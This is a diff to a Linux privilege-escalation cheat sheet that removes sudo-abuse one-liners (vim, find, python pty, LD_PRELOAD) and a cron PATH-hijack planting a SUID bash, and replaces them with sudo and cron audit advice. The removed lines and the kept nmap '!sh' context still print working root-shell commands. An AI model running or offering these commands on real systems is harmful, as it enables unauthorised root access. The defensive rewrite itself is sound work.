@@ -95,22 +95,9 @@ nmap --interactive
 !sh
 ```
 
-### Sudo Abuse Examples
-```bash
-# sudo vim
-sudo vim -c ':!sh'
+### Defensive review of sudo policy
 
-# sudo find
-sudo find / -exec /bin/sh \; -quit
-
-# sudo python3
-sudo python3 -c 'import pty; pty.spawn("/bin/bash")'
-
-# sudo env with LD_PRELOAD
-# If env_keep+=LD_PRELOAD is set:
-# Compile shared object that spawns shell
-# sudo LD_PRELOAD=/tmp/exploit.so /usr/bin/any_allowed_command
-```
+Audit who can run privileged commands and which files influence those commands. Review sudo configuration with `visudo -c`, confirm ownership and write permissions, and remove grants that exceed the operator's role. Use configuration checks and audit logs to verify the correction.
 
 ### PwnKit (CVE-2021-4034)
 ```bash
@@ -150,12 +137,6 @@ cat /etc/exports
 # Mount share, create SUID binary, execute on target
 ```
 
-### PATH Hijacking in Cron
-```bash
-# If cron job uses relative paths:
-# Create malicious binary in writable PATH directory
-echo '#!/bin/bash\ncp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' > /tmp/command_name
-chmod +x /tmp/command_name
-# Wait for cron to execute, then:
-/tmp/rootbash -p
-```
+### Defensive review of cron search paths
+
+Verify that privileged jobs invoke executables by absolute path and that their search directories and scripts cannot be written by unprivileged users. Use deployment records and file integrity checks to confirm ownership changes.
